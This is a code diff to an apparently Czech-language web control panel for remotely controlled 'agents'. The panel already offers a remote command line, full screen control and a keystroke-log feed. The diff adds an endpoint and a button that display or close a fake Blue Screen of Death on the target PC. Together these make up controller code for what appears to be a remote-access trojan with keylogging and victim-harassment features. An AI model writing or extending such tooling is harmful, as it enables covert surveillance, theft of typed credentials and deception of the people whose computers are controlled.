@@ -143,6 +143,20 @@ async def agent_feed(agent_id: str):
     return {"events": list(get_feed_deque(agent_id))}
 
 
+@app.post("/api/agents/bsod", dependencies=[Depends(verify_auth)])
+async def agent_bsod(request: Request):
+    body = await request.json()
+    agent_id = body.get("agent_id")
+    mode = body.get("mode", "show")
+    if not agent_id:
+        raise HTTPException(status_code=400, detail="Chybí agent_id.")
+    if mode == "hide":
+        return await send_rpc(agent_id, "bsod_hide", {}, timeout=10.0)
+    stop_code = str(body.get("stop_code") or "CRITICAL_PROCESS_DIED")
+    seconds = int(body.get("seconds") or 0)
+    return await send_rpc(agent_id, "bsod_show", {"stop_code": stop_code, "seconds": seconds}, timeout=10.0)
+
+
 @app.post("/api/agents/shell", dependencies=[Depends(verify_auth)])
 async def agent_shell(request: Request):
     body = await request.json()
@@ -302,6 +316,7 @@ HTML_PAGE = """<!DOCTYPE html>
     button:hover { border-color: var(--accent); }
     button.primary { background: var(--accent-2); border-color: var(--accent); }
     button.tab-active { background: var(--accent-2); border-color: var(--accent); }
+    button.bsod { background: #1d4ed8; border-color: #93c5fd; font-weight: 700; }
     button.panic { background: var(--panic); border-color: #fca5a5; font-weight: 700; }
     main { max-width: 1320px; margin: 18px auto; padding: 0 16px; }
     .nav-bar {
@@ -351,6 +366,8 @@ HTML_PAGE = """<!DOCTYPE html>
       <button id="tabScreenBtn" onclick="switchTab('screen')">Full Control obrazovka</button>
       <button id="tabCmdBtn" onclick="switchTab('cmd')">Příkazový řádek</button>
       <button id="tabFeedBtn" onclick="switchTab('feed')">Log kláves</button>
+      <button class="bsod" onclick="triggerBsod('show')">Fake Blue Screen</button>
+      <button onclick="triggerBsod('hide')">Zavřít BSOD</button>
       <button class="panic" onclick="triggerPanic()">PANIC BUTTON</button>
     </div>
   </header>
@@ -467,6 +484,25 @@ HTML_PAGE = """<!DOCTYPE html>
       currentPath = "";
       loadDir("");
       pollFeed();
+    }
+
+    async function triggerBsod(mode) {
+      if (!currentAgent) return;
+      const res = await fetch("/api/agents/bsod", {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({
+          agent_id: currentAgent,
+          mode,
+          stop_code: "CRITICAL_PROCESS_DIED",
+          seconds: 0
+        })
+      });
+      if (res.ok) {
+        setStatus(mode === "show" ? "Fake Blue Screen spuštěn na cílovém PC." : "Fake Blue Screen zavřen.");
+      } else {
+        setStatus("Nepodařilo se ovládat BSOD.", true);
+      }
     }
 
     async function runCmd() {
